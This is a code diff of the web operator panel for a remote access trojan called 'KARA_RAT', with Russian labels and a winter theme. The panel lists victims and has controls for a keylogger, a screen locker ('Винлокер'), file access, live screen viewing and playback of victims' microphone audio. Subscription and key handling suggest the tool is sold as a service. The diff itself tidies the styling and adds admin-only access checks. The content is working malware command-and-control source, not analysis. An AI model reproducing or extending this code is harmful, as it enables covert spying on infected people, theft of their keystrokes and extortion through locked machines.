@@ -6,197 +6,73 @@
 <title>KARA_RAT | ❄️ Winter Edition ❄️</title>
 <style>
 @import url('https://fonts.googleapis.com/css2?family=Inter:wght@400;600;700&display=swap');
-
-:root{
-  --bg-wall: #0a0e17;
-  --panel: rgba(17, 22, 31, 0.95); /* Убрал прозрачность для скорости */
-  --panel-2: rgba(26, 32, 44, 0.95);
-  --border: rgba(74, 158, 255, 0.15);
-  --border-light: rgba(74, 158, 255, 0.3);
-  --text: #e2e8f0;
-  --text-muted: #94a3b8;
-  --accent: #4a9eff;
-  --green: #4ad04a;
-  --red: #d04a4a;
-  --gold: #fbbf24;
-  --font: 'Inter', 'Segoe UI', Tahoma, sans-serif;
-  --font-mono: 'Consolas', 'Courier New', monospace;
-}
-
-*{box-sizing:border-box;margin:0;padding:0}
-html,body{height:100%}
-body{
-  font-family:var(--font);font-size:12px;color:var(--text);
-  background: #0a0e17 url('windaxp.jpg') center center / cover no-repeat fixed;
-  display:flex;flex-direction:column;overflow:hidden;user-select:none;
-  position: relative;
-}
-
-/* ЛЁГКИЙ СНЕГ */
-#snow-canvas {
-  position: fixed; top: 0; left: 0; width: 100%; height: 100%;
-  pointer-events: none; z-index: 0; opacity: 0.5;
-}
-
-/* Убрал backdrop-filter, чтобы не лагало при перетаскивании окон */
-.glass {
-  background: var(--panel);
-  border: 1px solid var(--border);
-  box-shadow: 0 4px 20px 0 rgba(0, 0, 0, 0.5);
-}
-
-/* Топ бар */
-.topbar{
-  height: 48px; background: rgba(10, 14, 23, 0.95);
-  border-bottom: 1px solid var(--border); display: flex; align-items: center;
-  padding: 0 20px; gap: 20px; flex-shrink: 0; z-index: 100;
-}
-.logo {
-  font-weight: 700; font-size: 16px; color: #fff; letter-spacing: 1px; display: flex; align-items: center; gap: 8px;
-  text-shadow: 0 0 10px rgba(74, 158, 255, 0.5);
-}
-.logo span { color: var(--accent); text-shadow: 0 0 15px var(--accent); }
+:root{--bg-wall:#0a0e17;--panel:rgba(17,22,31,0.95);--panel-2:rgba(26,32,44,0.95);--border:rgba(74,158,255,0.15);--border-light:rgba(74,158,255,0.3);--text:#e2e8f0;--text-muted:#94a3b8;--accent:#4a9eff;--green:#4ad04a;--red:#d04a4a;--gold:#fbbf24;--font:'Inter','Segoe UI',Tahoma,sans-serif;--font-mono:'Consolas','Courier New',monospace;}
+*{box-sizing:border-box;margin:0;padding:0}html,body{height:100%}
+body{font-family:var(--font);font-size:12px;color:var(--text);background:#0a0e17 url('windaxp.jpg') center center / cover no-repeat fixed;display:flex;flex-direction:column;overflow:hidden;user-select:none;position:relative;}
+#snow-canvas{position:fixed;top:0;left:0;width:100%;height:100%;pointer-events:none;z-index:0;opacity:0.5;}
+.glass{background:var(--panel);border:1px solid var(--border);box-shadow:0 4px 20px 0 rgba(0,0,0,0.5);}
+.topbar{height:48px;background:rgba(10,14,23,0.95);border-bottom:1px solid var(--border);display:flex;align-items:center;padding:0 20px;gap:20px;flex-shrink:0;z-index:100;}
+.logo{font-weight:700;font-size:16px;color:#fff;letter-spacing:1px;display:flex;align-items:center;gap:8px;text-shadow:0 0 10px rgba(74,158,255,0.5);}
+.logo span{color:var(--accent);text-shadow:0 0 15px var(--accent);}
 .nav-links{display:flex;gap:8px;}
-.nav-link{
-  color: var(--text-muted); cursor: pointer; transition: all 0.2s;
-  padding: 6px 12px; border-radius: 6px; font-weight: 600; font-size: 12px;
-}
-.nav-link:hover, .nav-link.active{
-  color: #fff; background: rgba(74, 158, 255, 0.15);
-}
-
-/* Кнопки */
-.btn-sm{
-  background: rgba(26, 32, 44, 0.9); border: 1px solid var(--border); color: var(--text);
-  padding: 6px 14px; border-radius: 6px; font-size: 11px; cursor: pointer; font-family: var(--font);
-  transition: all 0.15s ease; display: inline-flex; align-items: center; justify-content: center; gap: 6px;
-  font-weight: 600;
-}
-.btn-sm:hover{ border-color: var(--accent); color: var(--accent); background: rgba(74, 158, 255, 0.1); }
-.btn-sm.active{ border-color: var(--green); color: var(--green); background: rgba(74, 208, 74, 0.1); }
-
-/* Основная область */
-.main-container{
-  flex: 1; display: flex; overflow: hidden; position: relative; z-index: 10;
-  padding: 12px; gap: 12px; background: transparent;
-}
-
-/* Боковые панели */
-.sidebar-left{
-  width: 220px; display: flex; flex-direction: column; flex-shrink: 0; overflow-y: auto;
-  border-radius: 12px; padding: 12px 0;
-}
-.sidebar-title{
-  font-size: 10px; color: var(--text-muted); padding: 16px 20px 8px 20px;
-  text-transform: uppercase; letter-spacing: 2px; font-weight: 700;
-}
-.side-item{
-  display: flex; justify-content: space-between; align-items: center; padding: 12px 20px;
-  cursor: pointer; color: var(--text-muted); transition: all 0.15s ease;
-  border-left: 3px solid transparent; font-weight: 600;
-}
-.side-item:hover{ color: var(--text); background: rgba(255, 255, 255, 0.03); }
-.side-item.active{ color: #fff; background: rgba(74, 158, 255, 0.1); border-left-color: var(--accent); }
-.side-item .count{ font-size: 10px; color: var(--text); background: rgba(255, 255, 255, 0.1); padding: 2px 8px; border-radius: 12px; }
-.sidebar-footer{ margin-top: auto; border-top: 1px solid var(--border); padding: 16px 20px; font-size: 10px; color: var(--text-muted); line-height: 1.8; }
-
-/* Центр */
-.center-area{ flex: 1; display: flex; flex-direction: column; min-width: 0; }
-.center-toolbar{
-  height: 48px; display: flex; align-items: center; padding: 0 16px; gap: 8px;
-  border-radius: 12px 12px 0 0; border-bottom: 1px solid var(--border); flex-wrap: wrap;
-}
-.viewer{
-  flex: 1; position: relative; display: flex; align-items: center; justify-content: center;
-  background: rgba(0, 0, 0, 0.7); border-radius: 0 0 12px 12px; border: 1px solid var(--border);
-  overflow: hidden;
-}
-.viewer img{ max-width: 100%; max-height: 100%; object-fit: contain; }
-.no-signal{
-  text-align: center; font-family: var(--font-mono); color: var(--text-muted); font-size: 14px;
-  line-height: 1.8; letter-spacing: 2px; animation: pulse 2s infinite;
-}
-@keyframes pulse { 0%, 100% { opacity: 0.5; } 50% { opacity: 1; } }
-
-/* Правая панель */
-.sidebar-right{ width: 320px; display: flex; flex-direction: column; flex-shrink: 0; border-radius: 12px; }
-.right-header{
-  height: 48px; border-bottom: 1px solid var(--border); display: flex; justify-content: space-between;
-  align-items: center; padding: 0 16px; font-size: 12px; color: var(--text); font-weight: 700;
-}
-.search-box{ padding: 12px 16px; }
-.search-box input{
-  width: 100%; background: rgba(0, 0, 0, 0.4); border: 1px solid var(--border); color: var(--text);
-  padding: 10px 16px; font-family: var(--font); font-size: 12px; outline: none; border-radius: 8px;
-}
-.search-box input:focus{ border-color: var(--accent); }
-
-/* Окна */
-.win{
-  position: fixed; top: 80px; left: 140px; min-width: 400px; min-height: 200px;
-  background: var(--panel); border: 1px solid var(--border); border-radius: 12px;
-  box-shadow: 0 10px 40px rgba(0, 0, 0, 0.8);
-  display: flex; flex-direction: column; z-index: 10;
-}
-.win.maximized{ top: 48px !important; left: 0 !important; width: 100% !important; height: calc(100% - 48px) !important; border-radius: 0; }
-.win.minimized{ display: none; }
-.titlebar{
-  height: 40px; display: flex; align-items: center; padding: 0 16px; gap: 10px;
-  background: rgba(26, 32, 44, 0.9); border-radius: 12px 12px 0 0; cursor: move;
-  border-bottom: 1px solid var(--border);
-}
-.t-text{ flex: 1; font-size: 12px; color: var(--text); font-weight: 700; text-transform: uppercase; }
-.t-btns{ display: flex; gap: 6px; }
-.tb{ width: 24px; height: 24px; border: none; background: transparent; color: var(--text-muted); font-size: 16px; cursor: pointer; border-radius: 6px; }
-.tb:hover{ background: rgba(255, 255, 255, 0.1); color: #fff; }
-.tb-x:hover{ background: var(--red); color: #fff; }
-.win-body{ flex: 1; display: flex; overflow: auto; background: rgba(0, 0, 0, 0.2); padding: 16px; min-height: 0; flex-direction: column; gap: 12px; }
-
-/* Формы */
-fieldset{ border: 1px solid var(--border); padding: 16px; margin-bottom: 12px; background: rgba(0, 0, 0, 0.2); border-radius: 8px; }
-legend{ padding: 0 8px; font-weight: 700; color: var(--accent); font-size: 11px; text-transform: uppercase; }
-fieldset label{ display: flex; align-items: center; gap: 12px; margin-bottom: 12px; font-size: 12px; color: var(--text-muted); flex-wrap: wrap; }
-fieldset label input, fieldset label select{ flex: 1; min-width: 120px; padding: 8px 12px; border: 1px solid var(--border); font-family: var(--font); font-size: 12px; background: rgba(0, 0, 0, 0.4); color: #fff; outline: none; border-radius: 6px; }
-.xp-btn{ background: rgba(26, 32, 44, 0.8); border: 1px solid var(--border); border-radius: 6px; padding: 8px 16px; font-family: var(--font); font-size: 12px; cursor: pointer; color: var(--text); transition: all 0.15s; font-weight: 600; }
-.xp-btn:hover{ border-color: var(--accent); color: var(--accent); background: rgba(74,158,255,0.1); }
-.xp-primary{ background: rgba(74, 158, 255, 0.15); border-color: var(--accent); color: var(--accent); }
-.danger{ background: rgba(208, 74, 74, 0.1); border-color: var(--red); color: var(--red); }
-.danger:hover{ background: rgba(208, 74, 74, 0.2); }
-
-/* Логи */
-.log-panel{ background: rgba(0, 0, 0, 0.7); border: 1px solid var(--border); padding: 12px; font-family: var(--font-mono); font-size: 12px; color: var(--green); overflow-y: auto; white-space: pre-wrap; word-break: break-all; border-radius: 8px; }
-.log-panel::-webkit-scrollbar{ width: 8px; }
-.log-panel::-webkit-scrollbar-track{ background: rgba(0,0,0,0.3); }
-.log-panel::-webkit-scrollbar-thumb{ background: var(--border-light); border-radius: 4px; }
-
-/* Карточки эффектов */
-.effect-card{ border: 1px solid var(--border); padding: 16px; background: rgba(26, 32, 44, 0.4); border-radius: 8px; flex-shrink: 0; }
-.effect-title{ color: var(--accent); font-weight: 700; margin-bottom: 6px; font-size: 13px; }
-.effect-desc{ color: var(--text-muted); font-size: 11px; margin-bottom: 12px; line-height: 1.5; }
-
-/* Гирлянда в топбаре */
-.garland {
-  position: absolute; top: 0; left: 0; width: 100%; height: 3px;
-  background: linear-gradient(90deg, #ff0000, #ffa500, #ffff00, #00ff00, #00ffff, #0000ff, #ff00ff, #ff0000);
-  background-size: 200% 100%; animation: colorFlow 3s linear infinite;
-  box-shadow: 0 0 10px rgba(255,255,255,0.5); z-index: 999;
-}
-@keyframes colorFlow { 0% { background-position: 0% 50%; } 100% { background-position: 200% 50%; } }
-
-@media(max-width: 1024px){
-  .sidebar-left, .sidebar-right{ display: none; }
-  .win{ top: 60px !important; left: 0 !important; width: 100% !important; height: calc(100% - 60px) !important; border-radius: 0; }
-}
+.nav-link{color:var(--text-muted);cursor:pointer;transition:all 0.2s;padding:6px 12px;border-radius:6px;font-weight:600;font-size:12px;}
+.nav-link:hover,.nav-link.active{color:#fff;background:rgba(74,158,255,0.15);}
+.btn-sm{background:rgba(26,32,44,0.9);border:1px solid var(--border);color:var(--text);padding:6px 14px;border-radius:6px;font-size:11px;cursor:pointer;font-family:var(--font);transition:all 0.15s ease;display:inline-flex;align-items:center;justify-content:center;gap:6px;font-weight:600;}
+.btn-sm:hover{border-color:var(--accent);color:var(--accent);background:rgba(74,158,255,0.1);}
+.btn-sm.active{border-color:var(--green);color:var(--green);background:rgba(74,208,74,0.1);}
+.main-container{flex:1;display:flex;overflow:hidden;position:relative;z-index:10;padding:12px;gap:12px;background:transparent;}
+.sidebar-left{width:220px;display:flex;flex-direction:column;flex-shrink:0;overflow-y:auto;border-radius:12px;padding:12px 0;}
+.sidebar-title{font-size:10px;color:var(--text-muted);padding:16px 20px 8px 20px;text-transform:uppercase;letter-spacing:2px;font-weight:700;}
+.side-item{display:flex;justify-content:space-between;align-items:center;padding:12px 20px;cursor:pointer;color:var(--text-muted);transition:all 0.15s ease;border-left:3px solid transparent;font-weight:600;}
+.side-item:hover{color:var(--text);background:rgba(255,255,255,0.03);}
+.side-item.active{color:#fff;background:rgba(74,158,255,0.1);border-left-color:var(--accent);}
+.side-item .count{font-size:10px;color:var(--text);background:rgba(255,255,255,0.1);padding:2px 8px;border-radius:12px;}
+.sidebar-footer{margin-top:auto;border-top:1px solid var(--border);padding:16px 20px;font-size:10px;color:var(--text-muted);line-height:1.8;}
+.center-area{flex:1;display:flex;flex-direction:column;min-width:0;}
+.center-toolbar{height:48px;display:flex;align-items:center;padding:0 16px;gap:8px;border-radius:12px 12px 0 0;border-bottom:1px solid var(--border);flex-wrap:wrap;}
+.viewer{flex:1;position:relative;display:flex;align-items:center;justify-content:center;background:rgba(0,0,0,0.7);border-radius:0 0 12px 12px;border:1px solid var(--border);overflow:hidden;}
+.viewer img{max-width:100%;max-height:100%;object-fit:contain;}
+.no-signal{text-align:center;font-family:var(--font-mono);color:var(--text-muted);font-size:14px;line-height:1.8;letter-spacing:2px;animation:pulse 2s infinite;}
+@keyframes pulse{0%,100%{opacity:0.5;}50%{opacity:1;}}
+.sidebar-right{width:320px;display:flex;flex-direction:column;flex-shrink:0;border-radius:12px;}
+.right-header{height:48px;border-bottom:1px solid var(--border);display:flex;justify-content:space-between;align-items:center;padding:0 16px;font-size:12px;color:var(--text);font-weight:700;}
+.search-box{padding:12px 16px;}
+.search-box input{width:100%;background:rgba(0,0,0,0.4);border:1px solid var(--border);color:var(--text);padding:10px 16px;font-family:var(--font);font-size:12px;outline:none;border-radius:8px;}
+.search-box input:focus{border-color:var(--accent);}
+.win{position:fixed;top:80px;left:140px;min-width:400px;min-height:200px;background:var(--panel);border:1px solid var(--border);border-radius:12px;box-shadow:0 10px 40px rgba(0,0,0,0.8);display:flex;flex-direction:column;z-index:10;}
+.win.maximized{top:48px!important;left:0!important;width:100%!important;height:calc(100% - 48px)!important;border-radius:0;}
+.win.minimized{display:none;}
+.titlebar{height:40px;display:flex;align-items:center;padding:0 16px;gap:10px;background:rgba(26,32,44,0.9);border-radius:12px 12px 0 0;cursor:move;border-bottom:1px solid var(--border);}
+.t-text{flex:1;font-size:12px;color:var(--text);font-weight:700;text-transform:uppercase;}
+.t-btns{display:flex;gap:6px;}
+.tb{width:24px;height:24px;border:none;background:transparent;color:var(--text-muted);font-size:16px;cursor:pointer;border-radius:6px;}
+.tb:hover{background:rgba(255,255,255,0.1);color:#fff;}
+.tb-x:hover{background:var(--red);color:#fff;}
+.win-body{flex:1;display:flex;overflow:auto;background:rgba(0,0,0,0.2);padding:16px;min-height:0;flex-direction:column;gap:12px;}
+fieldset{border:1px solid var(--border);padding:16px;margin-bottom:12px;background:rgba(0,0,0,0.2);border-radius:8px;}
+legend{padding:0 8px;font-weight:700;color:var(--accent);font-size:11px;text-transform:uppercase;}
+fieldset label{display:flex;align-items:center;gap:12px;margin-bottom:12px;font-size:12px;color:var(--text-muted);flex-wrap:wrap;}
+fieldset label input,fieldset label select{flex:1;min-width:120px;padding:8px 12px;border:1px solid var(--border);font-family:var(--font);font-size:12px;background:rgba(0,0,0,0.4);color:#fff;outline:none;border-radius:6px;}
+.xp-btn{background:rgba(26,32,44,0.8);border:1px solid var(--border);border-radius:6px;padding:8px 16px;font-family:var(--font);font-size:12px;cursor:pointer;color:var(--text);transition:all 0.15s;font-weight:600;}
+.xp-btn:hover{border-color:var(--accent);color:var(--accent);background:rgba(74,158,255,0.1);}
+.xp-primary{background:rgba(74,158,255,0.15);border-color:var(--accent);color:var(--accent);}
+.danger{background:rgba(208,74,74,0.1);border-color:var(--red);color:var(--red);}
+.danger:hover{background:rgba(208,74,74,0.2);}
+.log-panel{background:rgba(0,0,0,0.7);border:1px solid var(--border);padding:12px;font-family:var(--font-mono);font-size:12px;color:var(--green);overflow-y:auto;white-space:pre-wrap;word-break:break-all;border-radius:8px;}
+.log-panel::-webkit-scrollbar{width:8px;}
+.log-panel::-webkit-scrollbar-track{background:rgba(0,0,0,0.3);}
+.log-panel::-webkit-scrollbar-thumb{background:var(--border-light);border-radius:4px;}
+.effect-card{border:1px solid var(--border);padding:16px;background:rgba(26,32,44,0.4);border-radius:8px;flex-shrink:0;}
+.effect-title{color:var(--accent);font-weight:700;margin-bottom:6px;font-size:13px;}
+.effect-desc{color:var(--text-muted);font-size:11px;margin-bottom:12px;line-height:1.5;}
+.garland{position:absolute;top:0;left:0;width:100%;height:3px;background:linear-gradient(90deg,#ff0000,#ffa500,#ffff00,#00ff00,#00ffff,#0000ff,#ff00ff,#ff0000);background-size:200% 100%;animation:colorFlow 3s linear infinite;box-shadow:0 0 10px rgba(255,255,255,0.5);z-index:999;}
+@keyframes colorFlow{0%{background-position:0% 50%;}100%{background-position:200% 50%;}}
+@media(max-width:1024px){.sidebar-left,.sidebar-right{display:none;}.win{top:60px!important;left:0!important;width:100%!important;height:calc(100% - 60px)!important;border-radius:0;}}
 </style>
 </head>
 <body>
-
-<!-- Гирлянда -->
 <div class="garland"></div>
-<!-- Лёгкий снег на Canvas -->
 <canvas id="snow-canvas"></canvas>
-
-<!-- TOP BAR -->
 <div class="topbar">
   <div class="logo">KARA<span>_RAT</span> <span style="font-size: 12px; color: var(--gold); margin-left: 8px; text-shadow: 0 0 10px var(--gold);">❄️ Winter</span></div>
   <div class="nav-links">
@@ -216,36 +92,27 @@ fieldset label input, fieldset label select{ flex: 1; min-width: 120px; padding:
     <select class="top-dropdown" style="background:rgba(26,32,44,0.8); border:1px solid var(--border); color:#fff; padding:6px 10px; border-radius:6px; outline:none;"><option id="headerUsername">-</option></select>
   </div>
 </div>
-
-<!-- MAIN LAYOUT -->
 <div class="main-container">
-
-  <!-- LEFT SIDEBAR -->
   <div class="sidebar-left glass">
     <div class="sidebar-title">Пульт</div>
     <div class="side-item active" onclick="openWindow('users'); setSideActive(this)">
       <span>Пользователи</span> <span class="count" id="leftVictimCount">0</span>
     </div>
-
     <div class="sidebar-title">Инструменты</div>
     <div class="side-item" onclick="openWindow('effects'); setSideActive(this)"><span>Эффекты</span><span class="count" id="count-effects">0</span></div>
     <div class="side-item" onclick="openWindow('locker'); setSideActive(this)"><span>Винлокер</span><span class="count" id="count-locker">0</span></div>
     <div class="side-item" onclick="openWindow('comp'); setSideActive(this)"><span>Компьютер</span><span class="count" id="count-comp">0</span></div>
     <div class="side-item" onclick="openWindow('pranks'); setSideActive(this)"><span>Приколы</span><span class="count" id="count-pranks">0</span></div>
-
     <div class="sidebar-title">Система</div>
     <div class="side-item" onclick="openWindow('protect'); setSideActive(this)"><span>Защита</span><span class="count" id="count-protect">0</span></div>
     <div class="side-item" onclick="openWindow('files'); setSideActive(this)"><span>Файлы</span><span class="count">-</span></div>
     <div class="side-item" onclick="openWindow('keylogger'); setSideActive(this)"><span>Кейлоггер</span><span class="count" id="count-keylogger">0</span></div>
-    <div class="side-item" onclick="openWindow('admin_panel'); setSideActive(this)"><span>Админка</span><span class="count" id="count-admin">-</span></div>
-
+    <div class="side-item" onclick="openWindow('admin_panel'); setSideActive(this)" id="navAdmin" style="display:none;"><span>Админка</span><span class="count" id="count-admin">-</span></div>
     <div class="sidebar-footer">
       ❄️ KARA RAT · Winter Edition<br>
       Сделано для комфортной работы.
     </div>
   </div>
-
-  <!-- CENTER VIEWER -->
   <div class="center-area">
     <div class="center-toolbar glass">
       <button class="btn-sm active" id="btn-admin" onclick="toggleBtn(this, 'admin')">Управление ВКЛ</button>
@@ -266,8 +133,6 @@ fieldset label input, fieldset label select{ flex: 1; min-width: 120px; padding:
       <img id="screenImg" style="display:none;" alt="">
     </div>
   </div>
-
-  <!-- RIGHT SIDEBAR -->
   <div class="sidebar-right glass">
     <div class="right-header">
       <span>Юзеры</span>
@@ -618,7 +483,6 @@ fieldset label input, fieldset label select{ flex: 1; min-width: 120px; padding:
   </div>
 </div>
 
-<!-- Modals -->
 <div id="newThreadModal" class="xp-modal" style="display:none; position:fixed; inset:0; background:rgba(0,0,0,0.8); z-index:5000; align-items:center; justify-content:center;">
   <div class="xp-dialog" style="background:var(--panel); border:1px solid var(--border); border-radius:12px; min-width:400px; box-shadow:0 20px 60px rgba(0,0,0,0.9);">
     <div class="titlebar" style="border-radius:12px 12px 0 0;"><span class="t-text">Новая тема</span><div class="t-btns"><button class="tb tb-x" onclick="closeNewThreadModal()">×</button></div></div>
@@ -634,59 +498,24 @@ fieldset label input, fieldset label select{ flex: 1; min-width: 120px; padding:
 </div>
 
 <script>
-// --- ЛЁГКИЙ СНЕГ НА CANVAS (20 снежинок) ---
 const canvas = document.getElementById('snow-canvas');
 const ctx = canvas.getContext('2d');
 let W = window.innerWidth, H = window.innerHeight;
 canvas.width = W; canvas.height = H;
-
 let flakes = [];
-const flakeCount = 20; // УМЕНЬШЕНО ДЛЯ FPS
-
-for (let i = 0; i < flakeCount; i++) {
-  flakes.push({
-    x: Math.random() * W,
-    y: Math.random() * H,
-    r: Math.random() * 1.5 + 1,
-    d: Math.random() * 1 + 0.5,
-    a: Math.random() * 0.5 + 0.2
-  });
-}
-
-function drawSnow() {
-  ctx.clearRect(0, 0, W, H);
-  ctx.fillStyle = "#fff";
-  for (let i = 0; i < flakeCount; i++) {
-    let f = flakes[i];
-    ctx.globalAlpha = f.a;
-    ctx.beginPath();
-    ctx.arc(f.x, f.y, f.r, 0, Math.PI * 2, true);
-    ctx.fill();
-    f.y += f.d;
-    f.x += Math.sin(f.y / 30) * 0.5;
-    if (f.y > H) { f.y = -5; f.x = Math.random() * W; }
-  }
-  requestAnimationFrame(drawSnow);
-}
+for (let i = 0; i < 20; i++) flakes.push({x:Math.random()*W,y:Math.random()*H,r:Math.random()*1.5+1,d:Math.random()*1+0.5,a:Math.random()*0.5+0.2});
+function drawSnow(){ctx.clearRect(0,0,W,H);ctx.fillStyle="#fff";for(let i=0;i<20;i++){let f=flakes[i];ctx.globalAlpha=f.a;ctx.beginPath();ctx.arc(f.x,f.y,f.r,0,Math.PI*2,true);ctx.fill();f.y+=f.d;f.x+=Math.sin(f.y/30)*0.5;if(f.y>H){f.y=-5;f.x=Math.random()*W;}}requestAnimationFrame(drawSnow);}
 drawSnow();
+window.addEventListener('resize', () => { W = window.innerWidth; H = window.innerHeight; canvas.width = W; canvas.height = H; });
 
-window.addEventListener('resize', () => {
-  W = window.innerWidth; H = window.innerHeight;
-  canvas.width = W; canvas.height = H;
-});
-
-// --- JS ЛОГИКА ---
 function $(id){ return document.getElementById(id); }
 function setText(id, v){ var el = $(id); if (el) el.innerText = v; }
 function escapeHtml(s){ return String(s == null ? '' : s).replace(/[&<>"']/g, function(m){ return {'&':'&amp;','<':'&lt;','>':'&gt;','"':'&quot;',"'":'&#39;'}[m]; }); }
 function appendLog(id, text){
   var el = $(id); if (!el) return;
   var cur = el.innerText;
-  if (cur === '> Ожидание...' || cur === '> Лог клавиш...' || cur === '> Нажми кнопку ниже...' || cur === '> Ожидание файла...' || cur === '> Лог очищен...' || cur === '> Очищено...') {
-    el.innerText = text;
-  } else {
-    el.innerText = cur + '\n' + text;
-  }
+  if (cur === '> Ожидание...' || cur === '> Лог клавиш...' || cur === '> Нажми кнопку ниже...' || cur === '> Ожидание файла...' || cur === '> Лог очищен...' || cur === '> Очищено...') el.innerText = text;
+  else el.innerText = cur + '\n' + text;
   el.scrollTop = el.scrollHeight;
 }
 
@@ -723,6 +552,8 @@ function isOnline(c){ return true; }
 function bringToFront(win){ win.style.zIndex = ++zTop; }
 
 window.openWindow = function(name){
+  if (name === 'admin_panel' && meRole !== 'admin') { alert('Доступ запрещён'); return; }
+  if (name === 'keys' && meRole !== 'admin') { alert('Доступ запрещён'); return; }
   var win = $('win-' + name);
   if (!win) return;
   win.style.display = 'flex';
@@ -919,8 +750,7 @@ function handleBin(ab){
       var i16 = new Int16Array(ab.slice(4));
       var f32 = new Float32Array(i16.length);
       for (var j = 0; j < i16.length; j++) f32[j] = i16[j] / 32768.0;
-      // ВАЖНО: частота 8000 Гц, чтобы звук не хрипел
-      var buf = audioCtx.createBuffer(1, f32.length, 8000); 
+      var buf = audioCtx.createBuffer(1, f32.length, 8000);
       buf.getChannelData(0).set(f32);
       var src = audioCtx.createBufferSource();
       src.buffer = buf;
@@ -1026,7 +856,7 @@ window.stopStream = function(){
 window.toggleMic = function(btn){
   if (!requireClient()) return;
   if (!audioCtx) {
-    try { audioCtx = new (window.AudioContext || window.webkitAudioContext)(); } catch(e){ return; }
+    try { audioCtx = new (window.AudioContext || window.webkitAudioContext)({ latencyHint: 'interactive' }); } catch(e){ return; }
   }
   if (isMicPlaying) {
     isMicPlaying = false;
@@ -1290,12 +1120,19 @@ window.closeNewThreadModal = function(){ var m = $('newThreadModal'); if (m) m.s
     document.documentElement.style.setProperty('--accent', savedAccent);
   }
   fetch('/me').then(r=>r.json()).then(me => {
+    meRole = me.role || 'user';
     setText('pUsername', me.username || 'local');
-    setText('pRole', me.role || 'user');
+    setText('pRole', meRole);
     setText('pSub', me.expires_at ? new Date(me.expires_at).toLocaleDateString() : 'Lifetime');
     setText('headerUsername', me.username || 'local');
-    if (me.role === 'admin') {
+    
+    // ПРОВЕРКА РОЛИ
+    if (meRole === 'admin') {
       var akp = $('adminKeyPanel'); if (akp) akp.style.display = 'block';
+      var navAdm = $('navAdmin'); if (navAdm) navAdm.style.display = 'flex';
+    } else {
+      var akp = $('adminKeyPanel'); if (akp) akp.style.display = 'none';
+      var navAdm = $('navAdmin'); if (navAdm) navAdm.style.display = 'none';
     }
   }).catch(()=>{});
 })();
